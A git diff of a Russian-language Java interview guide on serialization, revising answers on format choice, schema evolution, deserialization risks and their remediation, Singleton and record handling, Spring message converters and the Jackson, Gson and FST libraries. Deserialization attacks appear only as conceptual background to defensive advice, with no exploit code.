-    A[Какой формат?] --> B{Межъязыковой?}
-    B -->|Да| C{Человекочитаемый?}
-    B -->|Нет, только JVM| D{Максимальная скорость?}
-
-    C -->|Да| E[JSON<br/>Jackson]
-    C -->|Нет| F{Есть Schema Registry?}
-
-    F -->|Да| G[Avro]
-    F -->|Нет| H[Protobuf]
-
-    D -->|Да| I[Kryo]
-    D -->|Нет| J{Стандартный JDK?}
-
-    J -->|Да| K[Java Serialization<br/>⚠️ с фильтрами]
-    J -->|Нет| I
-
-    style E fill:#c8e6c9
-    style G fill:#c8e6c9
-    style H fill:#c8e6c9
-    style I fill:#c8e6c9
-    style K fill:#fff9c4
+```text
+Команда выбирает форматы для публичного HTTP API с ручной отладкой,
+межъязычного RPC на gRPC и долгоживущего журнала событий с reader/writer
+схемами. Какие условия различают эти три выбора?
 ```
 
-| Критерий | JSON | Protobuf | Avro | Kryo | Java Ser. |
-|----------|------|----------|------|------|-----------|
-| REST API | ✅ | ❌ | ❌ | ❌ | ❌ |
-| gRPC | ❌ | ✅ | ❌ | ❌ | ❌ |
-| Kafka events | ⚠️ | ✅ | ✅ | ❌ | ❌ |
-| Кэш (Redis) | ✅ | ✅ | ❌ | ✅ | ⚠️ |
-| Spark/Flink | ❌ | ❌ | ✅ | ✅ | ❌ |
-| RMI | ❌ | ❌ | ❌ | ❌ | ✅ |
-| Отладка | ✅ | ❌ | ❌ | ❌ | ❌ |
+```mermaid
+flowchart TB
+    A["Сервисы разных команд"] --> B["HTTP API для ручной отладки"]
+    A --> C["Межъязычный gRPC"]
+    A --> D["Архив с двумя схемами"]
+```
+
+Сначала определите требования к контракту, инструментам, эволюции и границе доверия. В сценарии JSON подходит для публичного HTTP API с ручной отладкой, Protobuf для типичного gRPC-контракта, Avro для журнала с отдельными схемами записи и чтения. Реестр схем может хранить несколько форматов, включая Avro, Protobuf и JSON Schema.
+
+
+
+| Сценарий | Подходящий выбор и условие |
+|----------|---------------------------|
+| Публичный HTTP API | JSON, если важны инструменты клиентов и читаемость |
+| Межъязычный gRPC | Protobuf со схемами и согласованной эволюцией тегов |
+| Журнал Kafka | Avro, Protobuf или JSON Schema с проверяемым контрактом |
+| Внутренний кэш JVM | Kryo, если стороны контролируют классы и настройки |
+| Legacy RMI | Java Serialization при контролируемой границе и фильтрации |
 
 ## Q30. (!) Почему в микросервисах обычно избегают `Java Serialization`?
+
+```text
+Сервис на Java пишет User v2, независимые потребители на Java и Go
+должны продолжить чтение событий во время rolling deploy. Как выбранный
+формат влияет на совместимость и владение контрактом?
+```
+
+```mermaid
+flowchart LR
+    A["Писатель · Java User v2"] --> B["Потребитель · Java User v1"]
+    A --> C["Потребитель · Go"]
+```
 
 Микросервисы строятся на независимом деплое и языковой неоднородности — а Java Serialization противоречит обоим принципам. Конкретно:
 
 1. **Сильная связность** — обе стороны должны иметь совместимые версии классов; при rolling deploy изменения классов нужно проверять на совместимость
-2. **Привязка к JVM** — сервис на `Python`, `Go` или `Node.js` такой поток просто не прочитает
+2. **Привязка к JVM** – сервис на `Python`, `Go` или `Node.js` такой поток не прочитает средствами обычной модели и стандартного межъязыкового контракта
 3. **Безопасность** — gadget chains делают приём недоверенных данных крайне опасным (см. Q16)
-4. **Наблюдаемость** — бинарь нечитаем: его не залогировать и не посмотреть в инструментах мониторинга
-5. **Производительность** — парадоксально, но из-за рефлексии и метаданных это медленнее большинства альтернатив
-6. **Эволюция контрактов** — нет версионирования схем и Schema Registry, контракт меняется «вслепую»
+4. **Наблюдаемость** – для просмотра полей нужны средства декодирования и совместимый контракт
+5. **Производительность** зависит от объёма метаданных, графа и нагрузки. Сравнение требует измерений
+6. **Эволюция контрактов** – формат по умолчанию связан с классами. Независимую схему и контроль её эволюции нужно вводить на уровне приложения
 
-```mermaid
-graph LR
-    A[Service A<br/>Java 17<br/>User v2] -->|Java Serialization<br/>❌ User v1 ≠ v2| B[Service B<br/>Java 11<br/>User v1]
-    A -->|Protobuf/JSON<br/>✅ Совместимые схемы| B
-    style A fill:#e1f5fe
-    style B fill:#e1f5fe
-```
+
 
 В микросервисах используют: `JSON` (для REST API), `Protobuf` (для gRPC), `Avro` (для event streaming с [Kafka](../../messaging/kafka-interview.md)). Подробнее о сериализации в контексте обмена сообщениями: [Apache Kafka](../../messaging/kafka-interview.md).
 
 ## Q31. Как организовать версионирование схем в микросервисной архитектуре?
+
+```text
+Сервис v3 должен перечитывать непрерывный архив, в котором есть события
+схем v1 и v2. Во время выката часть читателей ещё на v2.
+Какие направления совместимости нужны и с какими версиями их проверять?
+```
 
 Цель версионирования — менять контракт так, чтобы старые и новые сервисы продолжали понимать друг друга во время постепенного выката. Каждый формат решает это по-своему:
 
@@ -1058,19 +1280,19 @@ message User {
   int32 age = 2;
   // v2: добавлено новое поле (backward compatible)
   string email = 3;
-  // НЕЛЬЗЯ: менять тип поля, переиспользовать удалённые номера
+  // Проверьте правила wire compatibility для смены типа.
   reserved 5, 6;        // зарезервировать удалённые номера
   reserved "old_field"; // зарезервировать удалённые имена
 }
 ```
 
 **2. Avro + Schema Registry:**
-```
-Producer → Schema Registry → Consumer
-   ↓            ↓               ↓
- Writer      Хранение        Reader
- Schema      + проверка       Schema
-             совместимости
+```text
+Producer ── запись с ID схемы ──→ Broker ──→ Consumer
+   │                                            │
+   └─ writer schema ↔ Schema Registry ↔ writer schema
+                                                │
+                                         reader schema
 ```
 
 Режимы совместимости в Schema Registry:
@@ -1086,84 +1308,57 @@ GET /api/v2/users   → UserDto v2
 Accept: application/vnd.api.v2+json
 ```
 
+В Confluent Schema Registry режим без `_TRANSITIVE` сравнивает новую схему с последней зарегистрированной. Для чтения архива v1 и v2 новым потребителем проверьте `BACKWARD_TRANSITIVE` или выполните эквивалентную проверку всех нужных пар. Если старый читатель должен прочитать новые записи, отдельно проверьте направление `FORWARD`. При требовании обеих гарантий по всей истории подходит `FULL_TRANSITIVE`. [Confluent, режимы совместимости](https://docs.confluent.io/platform/current/schema-registry/fundamentals/schema-evolution.html#compatibility-types)
+
 ## Q32. Как сериализация связана с паттернами обмена сообщениями?
+
+```text
+При восстановлении read model нужно прочитать три года событий.
+Те же команды принимаются через HTTP API, а компенсация саги может
+прийти от сервиса предыдущей версии. Какие контракты тестировать?
+```
+
+```mermaid
+flowchart LR
+    J["Архив событий за три года"] --> P["Восстановление read model"]
+    H["HTTP"] --> C["Обработка команд"]
+    S["Предыдущая версия сервиса"] --> K["Компенсация саги"]
+```
 
 Выбор формата — не деталь, а архитектурное решение: в messaging-системах от него зависит, переживёт ли система эволюцию схем. По паттернам это видно особенно ясно:
 
-- **Event Sourcing** — события хранятся вечно и должны читаться годы спустя, поэтому критична forward/backward-совместимость. Лучший выбор — `Avro` с Schema Registry или `Protobuf` с `reserved`-полями.
-- **CQRS** — у команд и запросов разные требования, поэтому форматы можно разделить: `JSON` для REST-команд, `Protobuf` для внутренних событий.
+- **Event Sourcing** – события хранят по требованиям системы и должны читать при восстановлении за весь доступный период. Проверьте новые читатели на старых событиях или задайте преобразование старых версий. Старые читатели новых событий нужны отдельно, например при одновременной работе версий.
+- **CQRS** – у команд и запросов разные требования, поэтому форматы можно разделить: `JSON` для HTTP-команд, `Protobuf` для внутренних событий.
 - **Saga Pattern** — компенсирующие транзакции опираются на надёжную десериализацию сообщений между сервисами; несовместимость схем способна «подвесить» сагу на середине.
 
-```mermaid
-graph TB
-    subgraph "Выбор формата по паттерну"
-        A[REST API] -->|JSON| F[Human-readable]
-        B[gRPC] -->|Protobuf| G[Типизированный контракт]
-        C[Event Streaming] -->|Avro| H[Эволюция схем]
-        D[Internal Cache] -->|Kryo| I[Максимальная скорость]
-        E[Legacy RMI] -->|Java Ser.| J[⚠️ Миграция]
-    end
-    style J fill:#fff9c4
-```
+
 
 Подробнее о [паттернах обмена сообщениями в Kafka](../../messaging/kafka-interview.md) и [паттернах проектирования](../../design-patterns/design-patterns-interview.md).
 
 ## Q33. (!) Десериализация как вектор атаки — OWASP и реальные эксплойты
 
-Небезопасная десериализация — признанная критическая уязвимость: в **OWASP Top 10** она была отдельным пунктом A8:2017 (Insecure Deserialization), а в редакции 2021 вошла в A08:2021 — Software and Data Integrity Failures.
-
-**Почему Java Serialization опаснее прочих форматов:**
-
-1. JVM исполняет код прямо в процессе чтения — срабатывают `readObject`, статические инициализаторы, конструкторы
-2. В classpath типичного enterprise-приложения (Spring, Hibernate) уже лежат **gadget-классы** с опасными `readObject` — арсенал для атаки готов
-3. Атакующему не нужен секрет: достаточно подменить сериализованный поток на входе
-
-**Реальные уязвимости:**
-
-| CVE | Продукт | Эксплойт |
-|-----|---------|---------|
-| CVE-2015-4852 | Oracle WebLogic | Apache Commons Collections gadget chain — RCE |
-| CVE-2016-0792 | Jenkins | RCE через сериализованный объект в API |
-| CVE-2016-4437 | Apache Shiro | RememberMe cookie — Base64+шифрование+Java Ser. = RCE |
-| CVE-2017-7525 | Jackson | `enableDefaultTyping` + `JdbcRowSetImpl` = SSRF/RCE |
-
-**Apache Shiro — показательный пример:**
-
-```
-Атакующий
-  → модифицирует RememberMe cookie (Base64 → AES-CBC → Java Serialization)
-  → сервер десериализует без проверки
-  → гаджет-цепочка Commons Collections выполняет произвольную команду
+```text
+Аудит выявил сервис, который передаёт пользовательский файл в Java
+ObjectInputStream, а после чтения проверяет ожидаемый класс. Публичные
+загрузки можно перевести на другой формат. Как устранить причину риска
+и как проверить исправление без эксплуатации?
 ```
 
-**Защита согласно OWASP:**
-1. Не десериализовать данные из ненадёжных источников
-2. Подписывать сериализованные данные (HMAC) — проверять до десериализации
-3. `ObjectInputFilter` — белый список классов
-4. Изолировать десериализацию в отдельном процессе с минимальными правами
-5. Логировать все попытки десериализации (Java Flight Recorder, `java.io.serialization` event)
-6. Удалять из classpath известные gadget-библиотеки старых версий
+OWASP выделял небезопасную десериализацию как A8:2017. В OWASP Top 10:2025 она входит в A08 Software or Data Integrity Failures. Исторический пример для анализа последствий и исправления даёт бюллетень Oracle по WebLogic CVE-2015-4852. [OWASP Top 10:2025, A08](https://owasp.org/Top10/2025/A08_2025-Software_or_Data_Integrity_Failures/) · [Бюллетень Oracle](https://www.oracle.com/security-alerts/alert-cve-2015-4852.html)
 
-```java
-// Проверка подписи ДО десериализации
-byte[] data = receiveData();
-byte[] signature = receiveSignature();
+Для публичного входа из сценария замените универсальное восстановление графа декодированием фиксированной модели. Ограничьте вход и проверьте инварианты. Для изолированного пути старых архивов выясните происхождение файла перед чтением, настройте разрешённые классы и бюджеты, проверяйте работу фильтра и своевременно обновляйте зависимости.
 
-// Верифицировать HMAC-SHA256
-if (!verifyHmac(data, signature, secretKey)) {
-    throw new SecurityException("Invalid signature — possible tampering");
-}
-
-// Только после успешной проверки — десериализация с фильтром
-try (var ois = new ObjectInputStream(new ByteArrayInputStream(data))) {
-    ois.setObjectInputFilter(myAllowList);
-    return (MyDto) ois.readObject();
-}
-```
+Подтвердите результат обычными контрактными тестами. Корректная публичная загрузка проходит через новый декодер. Неподдерживаемые форматы отклоняются до вызова объектного потока. Тест локального читателя с безвредным известным типом вне списка подтверждает отказ фильтра, а разрешённый снимок по-прежнему читается.
 
 ## Q34. (!) Как `readResolve()` обеспечивает Singleton при десериализации?
 
-Десериализация всегда **создаёт новый объект** в обход приватного конструктора — а Singleton как раз держится на том, что конструктор приватный и экземпляр один. Поэтому наивный сериализуемый Singleton после round-trip даёт второй экземпляр и инвариант ломается:
+```text
+JDK 21. Один ClassLoader, final Serializable-класс с private конструктором
+и static INSTANCE. Сравниваем INSTANCE == restored после независимого
+доверенного round-trip. Что будет с обычной формой и как сохранить идентичность?
+```
+
+При независимом чтении обычной сериализуемой формы создаётся новый объект в обход приватного конструктора сериализуемого класса. `static INSTANCE` принадлежит классу текущего загрузчика. Поэтому наивный сериализуемый Singleton после round-trip даёт второй экземпляр и инвариант ломается:
 
 ```java
 // Сломанный Singleton
@@ -1180,7 +1375,7 @@ BrokenSingleton s2 = deserialize(bytes);
 System.out.println(s1 == s2); // false! Singleton нарушен
 ```
 
-**Решение — `readResolve()`.** JVM вызывает его сразу после десериализации и подставляет то, что он вернёт; лишний экземпляр уходит в мусор. Возвращаем из него единственный `INSTANCE` — и Singleton снова цел:
+**Решение – `readResolve()`.** JVM вызывает его сразу после десериализации и подставляет то, что он вернёт; временный экземпляр может быть освобождён, когда на него не остаётся ссылок. Возвращаем из него единственный `INSTANCE` – и Singleton снова цел:
 
 ```java
 public class Singleton implements Serializable {
@@ -1223,12 +1418,24 @@ public enum EnumSingleton {
 
 JVM гарантирует, что `enum`-константы десериализуются в единственный экземпляр — без `readResolve()`.
 
+В этом примере выполняется `INSTANCE == restored` в одном загрузчике классов. Подмена не исправляет ссылки, которые уже установлены при десериализации циклического графа (Q9). Константа `enum` представляет единственный экземпляр на свой загруженный тип (Q12).
+
 ## Q35. Что такое `serialPersistentFields` и когда его использовать?
+
+```text
+JDK 21. В доверенном архиве сохранялось поле String name.
+В новой версии физическое поле называется fullName, старый поток должен
+прочитаться, а прежний читатель должен понимать новые записи.
+```
 
 `serialPersistentFields` объявляет сериализованную форму класса как явный контракт — список «виртуальных» полей с именами и типами, отвязанный от реальных полей. По умолчанию сериализованный формат определяется именами полей класса, поэтому переименование поля ломает совместимость. `serialPersistentFields` разрывает эту связь: формат остаётся стабильным, а физические поля можно переименовывать и рефакторить, лишь бы `writeObject`/`readObject` правильно мапили их на имена из контракта.
 
 ```java
+import java.io.*;
+
 public class FlexibleClass implements Serializable {
+    @java.io.Serial
+    private static final long serialVersionUID = 1L;
     // Список сериализуемых "виртуальных" полей
     @java.io.Serial
     private static final ObjectStreamField[] serialPersistentFields = {
@@ -1269,7 +1476,16 @@ public class FlexibleClass implements Serializable {
 
 **Важно:** `serialPersistentFields` должно быть `private static final` с точно таким именем — иначе JVM игнорирует его.
 
+В сценарии `1L` должен совпадать с UID прежней версии. Сохраните прежний тип поля `name` и проверьте оба направления чтения отдельными сборками. `GetField.defaulted("name")` позволяет отличить отсутствующее поле от сохранённого `null`. [Java SE 21, сериализуемые поля](https://docs.oracle.com/en/java/javase/21/docs/specs/serialization/serial-arch.html#defining-serializable-fields-for-a-class)
+
 ## Q36. Как сериализация работает с наследованием и `abstract class`?
+
+```text
+JDK 21. Concrete extends abstract Ledger implements Serializable.
+Ledger тоже Serializable, Ledger extends Root, Root не Serializable.
+У трёх уровней есть обычные поля, в Root есть доступный no-arg конструктор.
+Как восстанавливаются состояние и конструкторы каждого уровня?
+```
 
 Поведение зависит от того, где в иерархии стоит `Serializable`. Главное правило простое: поля сериализуются ровно до того уровня иерархии, который сериализуем, а всё, что выше несериализуемого предка, восстанавливается через его no-arg конструктор. Разберём три типичных случая.
 
@@ -1277,11 +1493,11 @@ public class FlexibleClass implements Serializable {
 
 ```java
 // Serializable распространяется на подклассы
-public class Animal implements Serializable {
+class Animal implements Serializable {
     private String name;
 }
 
-public class Dog extends Animal {
+class Dog extends Animal {
     private String breed;
     // Dog автоматически Serializable, breed тоже сериализуется
 }
@@ -1290,13 +1506,13 @@ public class Dog extends Animal {
 **2. Родительский класс НЕ `Serializable`:**
 
 ```java
-public class Base { // не Serializable
+class Base { // не Serializable
     private int baseField = 42; // НЕ сериализуется
     // ОБЯЗАТЕЛЬНО нужен конструктор по умолчанию!
     public Base() { baseField = 0; } // вызовется при десериализации Child
 }
 
-public class Child extends Base implements Serializable {
+class Child extends Base implements Serializable {
     private int childField = 10; // сериализуется
 
     // При десериализации:
@@ -1309,14 +1525,14 @@ public class Child extends Base implements Serializable {
 
 ```java
 // Абстрактный класс может быть Serializable
-public abstract class AbstractEntity implements Serializable {
+abstract class AbstractEntity implements Serializable {
     private static final long serialVersionUID = 1L;
     private Long id;
 
-    // serialVersionUID определяется иерархией отдельно для каждого класса
+    // UID задаётся отдельно для каждого класса
 }
 
-public class UserEntity extends AbstractEntity {
+class UserEntity extends AbstractEntity {
     private static final long serialVersionUID = 2L; // свой UID!
     private String username;
 }
@@ -1327,13 +1543,29 @@ public class UserEntity extends AbstractEntity {
 | Ситуация | Что происходит | Что нужно |
 |----------|----------------|-----------|
 | Parent `Serializable`, Child нет | Child тоже сериализуется | Пометить нужные поля `transient` |
-| Parent не `Serializable` | Поля Parent не сериализуются | Parent обязан иметь `public`/`protected` no-arg конструктор |
-| Abstract class `Serializable` | Все конкретные подклассы сериализуются | Каждый класс должен иметь свой `serialVersionUID` |
+| Первый предок без `Serializable` | Его поля не входят в стандартную форму | Нужен доступный no-arg конструктор, в том числе package-private при доступе из того же пакета |
+| Abstract class `Serializable` | Потомки наследуют Serializable, сохраняются поля обоих уровней | Для каждого обычного класса с долговечной формой отдельно задайте `serialVersionUID` |
 | Интерфейс `Serializable` | Все реализации должны поддерживать сериализацию | Документировать контракт |
+
+В условии `Concrete` уже наследует `Serializable` у `Ledger`. Состояние обоих уровней читается из потока, `Root` инициализируется через свой конструктор. Повторное объявление интерфейса в `Concrete` ничего не меняет. [Java SE 21, чтение объектов](https://docs.oracle.com/en/java/javase/21/docs/specs/serialization/input.html#the-objectinputstream-class)
 
 ## Q37. (!) Как Spring обрабатывает сериализацию через `HttpMessageConverter`?
 
-`HttpMessageConverter` — абстракция Spring MVC и WebFlux, превращающая объект в тело HTTP-ответа и парсящая тело запроса обратно в объект. Когда вы возвращаете DTO из `@RestController`, Spring сам подбирает подходящий конвертер по заголовку `Content-Type`/`Accept` и через него выполняет сериализацию. То есть в REST-приложении сериализацией занимаются именно конвертеры, а не вы напрямую.
+```text
+Boot 3.5, Spring MVC 6.2. POST принимает DTO из application/json.
+Возвращается DTO, настроены конвертеры JSON и XML для этого типа.
+Accept: application/xml. Как выбираются обработчики чтения и записи?
+```
+
+```mermaid
+sequenceDiagram
+    participant C as Клиент
+    participant M as Spring MVC
+    C->>M: POST JSON, Accept XML
+    M-->>C: ответ
+```
+
+В Servlet-стеке Spring MVC 6.2 `HttpMessageConverter` читает тело запроса и пишет тело ответа. Для `@RequestBody` учитываются тип аргумента, `Content-Type` и `canRead` конвертера. Для ответа согласуются `Accept`, `produces`, тип результата и `canWrite`. В заданном сценарии запрос читает JSON-конвертер, а ответ пишет XML-конвертер. У WebFlux отдельные реактивные контракты `HttpMessageReader` и `HttpMessageWriter`.
 
 ```mermaid
 graph LR
@@ -1346,7 +1578,7 @@ graph LR
 
 | Конвертер | Media Type | Описание |
 |-----------|-----------|---------|
-| `MappingJackson2HttpMessageConverter` | `application/json` | Jackson ObjectMapper (по умолчанию) |
+| `MappingJackson2HttpMessageConverter` | `application/json` | Jackson 2 ObjectMapper (по умолчанию в Boot 3.5) |
 | `GsonHttpMessageConverter` | `application/json` | Gson (нужно подключать) |
 | `StringHttpMessageConverter` | `text/plain`, `text/*` | Строки без преобразования |
 | `ByteArrayHttpMessageConverter` | `application/octet-stream` | Сырые байты |
@@ -1368,7 +1600,7 @@ public class JacksonConfig {
                 DeserializationFeature.FAIL_ON_UNKNOWN_PROPERTIES
             )
             .featuresToEnable(MapperFeature.DEFAULT_VIEW_INCLUSION)
-            .modules(new JavaTimeModule())
+            .modulesToInstall(new JavaTimeModule())
             .serializationInclusion(JsonInclude.Include.NON_NULL);
     }
 }
@@ -1379,12 +1611,11 @@ public class JacksonConfig {
 ```java
 @GetMapping(value = "/users/{id}", produces = {
     MediaType.APPLICATION_JSON_VALUE,
-    MediaType.APPLICATION_XML_VALUE,
-    "application/x-protobuf"
+    MediaType.APPLICATION_XML_VALUE
 })
 public UserDto getUser(@PathVariable Long id) {
     return userService.findById(id);
-    // Spring выберет конвертер по Accept-заголовку клиента
+    // Для XML нужен конвертер, умеющий писать UserDto.
 }
 ```
 
@@ -1410,14 +1641,22 @@ public HttpMessageConverter<MyFormat> myConverter() {
 }
 ```
 
+Один `produces` не добавляет кодек для произвольного DTO. Например, `ProtobufHttpMessageConverter` пишет подходящие типы Protobuf, а не любой Java-объект. Пример customizer рассчитан на Boot 3.5 и Jackson 2. Boot 4.0 по умолчанию предпочитает Jackson 3. [Spring Boot 3.5, Servlet](https://docs.spring.io/spring-boot/3.5/reference/web/servlet.html#web.servlet.spring-mvc.message-converters) · [Spring Boot 4.0, JSON](https://docs.spring.io/spring-boot/4.0/reference/features/json.html)
+
 ## Q38. (!) Jackson vs Gson — углублённое сравнение для Spring-проектов
+
+```text
+Java 21. В Spring MVC на Boot 3.5 требуется JSON round-trip для
+record UserDto(String name, int age), а для большого ответа хотят читать
+записи по одной. Сравните Jackson 2.19 и Gson 2.10+.
+```
 
 Базовое сравнение уже в Q22. Здесь — детали, критичные для production Spring-проектов:
 
 **Поддержка Java современных конструкций:**
 
 ```java
-// Jackson 2.12+ — полная поддержка record
+// Пример для Jackson 2.19, поддержка record появилась в 2.12.
 public record UserDto(String name, int age) {}
 
 ObjectMapper mapper = new ObjectMapper();
@@ -1437,9 +1676,18 @@ Gson gson = new Gson();
 ```java
 // Jackson Streaming API — минимальный overhead
 try (JsonParser parser = mapper.getFactory().createParser(json)) {
-    while (parser.nextToken() != JsonToken.END_OBJECT) {
-        String fieldName = parser.getCurrentName();
-        // Обработка без создания промежуточных объектов
+    if (parser.nextToken() != JsonToken.START_OBJECT) {
+        throw new IOException("Expected object");
+    }
+    while (parser.nextToken() == JsonToken.FIELD_NAME) {
+        String name = parser.currentName();
+        if (parser.nextToken() == null) {
+            throw new EOFException("Missing value for " + name);
+        }
+        parser.skipChildren();
+    }
+    if (!parser.hasToken(JsonToken.END_OBJECT)) {
+        throw new IOException("Expected object end");
     }
 }
 
@@ -1465,7 +1713,15 @@ Gson gson = new GsonBuilder()
 - Gson выбирают, если его возможностей и интеграции достаточно для требований проекта
 - Для Android сравнивают размер, совместимость и возможности конкретных версий библиотек
 
+Для массива DTO читайте границы массива токенами и передавайте по одному объекту в `ObjectReader` или `TypeAdapter`. Для выбора Gson в автонастроенном MVC Boot 3.5 добавьте зависимость и укажите `spring.http.converters.preferred-json-mapper=gson`. Конкретный mapper и его правила проверяйте на контексте приложения. [Spring Boot 3.5, JSON](https://docs.spring.io/spring-boot/3.5/reference/features/json.html)
+
 ## Q39. FST — быстрый аналог Java Serialization
+
+```text
+В кэше лежат старые записи ObjectOutputStream. Команда рассматривает
+FST 2.57 для нового JVM-кэша. Нужно понять, сохранится ли чтение старых
+байтов, и проверить пригодность версии на целевой JDK.
+```
 
 **FST** (Fast Serialization) — альтернативная бинарная библиотека для JVM. Она может работать с существующими моделями, но пишет собственный формат: замена вызовов не делает её поток совместимым с `ObjectInputStream`. Применимость и скорость нужно проверять на конкретных типах и версии библиотеки.
 
@@ -1493,12 +1749,12 @@ User restored = (User) conf.asObject(bytes);
 
 | Характеристика | Java Serialization | FST | Kryo |
 |----------------|-------------------|-----|------|
-| Требует `Serializable` | Да | Да (совместимость) | Нет |
+| Обычный DTO | `Serializable` | В 2.57 по умолчанию `Serializable`, с исключениями для специальных типов и сериализаторов | Маркер не требуется |
 | Скорость | Зависит от нагрузки | Зависит от нагрузки | Зависит от нагрузки |
-| Размер | Большой | Меньше | Меньший |
-| Thread-safe | Да | Конфигурация shared, экземпляры нет | Нет |
+| Размер | Зависит от графа | Зависит от графа | Зависит от графа |
+| Совместное использование | Потоками управляют отдельно | Настройте общую конфигурацию до работы, потоки используйте отдельно | По экземпляру на поток или эксклюзивно из пула |
 | Межъязыковость | Нет | Нет | Нет |
-| Drop-in замена | — | Требуется проверка формата и типов | Требуется проверка формата и типов |
+| Чтение старого потока JDK | Штатный читатель при совместимом классе | Отдельный кодек | Отдельный кодек |
 
 **FST и Kryo:** оба требуют проверки на реальной модели; ни один не следует считать заменой стандартного формата потока без миграции.
 
@@ -1506,29 +1762,43 @@ User restored = (User) conf.asObject(bytes);
 - Привязан к JVM
 - Актуальность релизов и поддержку версии Java нужно проверить перед выбором
 - Не подходит для межъязыковой коммуникации
-- Нет официальной поддержки Java record и sealed classes
+- В проверенном запуске на Microsoft OpenJDK 21.0.10 без дополнительных JVM-флагов `FSTConfiguration.createDefaultConfiguration()` выбросил `InaccessibleObjectException`. Поддержку целевой JDK и используемых типов, включая `record`, проверяйте до миграции.
 
 **Типичный use case:** кэширование объектов в Redis внутри JVM-приложения, где нужна скорость, но классы уже `Serializable`.
 
+При смене кодека пометьте новые записи версией формата или смените namespace кэша. Для долговечных данных предусмотрите миграцию через прежний доверенный читатель. [Исходники артефакта FST 2.57](https://repo.maven.apache.org/maven2/de/ruedigermoeller/fst/2.57/fst-2.57-sources.jar) · [Репозиторий FST](https://github.com/RuedigerMoeller/fast-serialization)
+
 ## Q40. Как JVM восстанавливает `record` при десериализации?
+
+```text
+JDK 21. В доверенном потоке v1 содержится record PositiveRange(int min, int max)
+со значениями (2, 5). Читатель v2 добавил int step и требует step > 0
+в каноническом конструкторе. Полное имя класса сохранено, UID различаются.
+Чем завершится чтение с v2?
+```
 
 Это углубление Q19: важен путь восстановления компонентов и место проверки инвариантов.
 
 При записи сериализуемого `record` JVM сохраняет значения его компонентов. При чтении она сопоставляет компоненты потока с компонентами текущего класса и передаёт их **каноническому конструктору**. Если компонента в старом потоке нет, конструктор получает значение по умолчанию для её типа. Проверки конструктора выполняются и при таком чтении.
 
 ```java
-public record PositiveRange(int min, int max) implements Serializable {
+public record PositiveRange(int min, int max, int step) implements Serializable {
+    @java.io.Serial
+    private static final long serialVersionUID = 2L;
+
     public PositiveRange {
-        if (min < 0 || max < 0 || min > max) {
+        if (min < 0 || max < 0 || min > max || step <= 0) {
             throw new IllegalArgumentException("invalid range");
         }
     }
 }
 ```
 
-Если поток содержит `min=-1`, конструктор отклонит значение, а чтение завершится `InvalidObjectException` с исходной ошибкой в причине. Поэтому при изменении компонентов нужно проверять, допустимы ли значения по умолчанию для старых потоков.
+В сценарии `step` отсутствует в доверенной записи v1 и становится `0`. Канонический конструктор v2 выбрасывает `IllegalArgumentException`. Читатель получает `InvalidObjectException` с исходной ошибкой в причине. Различие UID для record само по себе чтение не блокирует. Если нужен переход без миграции, сначала определите допустимый смысл для отсутствующего компонента.
 
-У `record` собственные `writeObject`, `readObject` и `readObjectNoData` не участвуют в механизме. Методы `writeReplace` и `readResolve` могут заменять объект. `serialVersionUID` по умолчанию равен `0L`, а требование совпадения UID при чтении `record` не действует. `ObjectInputFilter` можно применять при чтении потока, но он не заменяет проверку доверия к данным.
+У `record` собственные `writeObject`, `readObject` и `readObjectNoData` не участвуют в механизме. Объявление `serialPersistentFields` тоже игнорируется. Методы `writeReplace` и `readResolve` могут заменять объект. `serialVersionUID` по умолчанию равен `0L`, а требование совпадения UID при чтении `record` не действует. `ObjectInputFilter` можно применять при чтении потока, но он не заменяет проверку доверия к данным.
+
+Цикл, проходящий от компонента к содержащему его record, не сохраняется. Компоненты читаются до создания экземпляра. [Java SE 21, сериализация record](https://docs.oracle.com/en/java/javase/21/docs/specs/serialization/serial-arch.html#serialization-of-records)
 
 ---
 
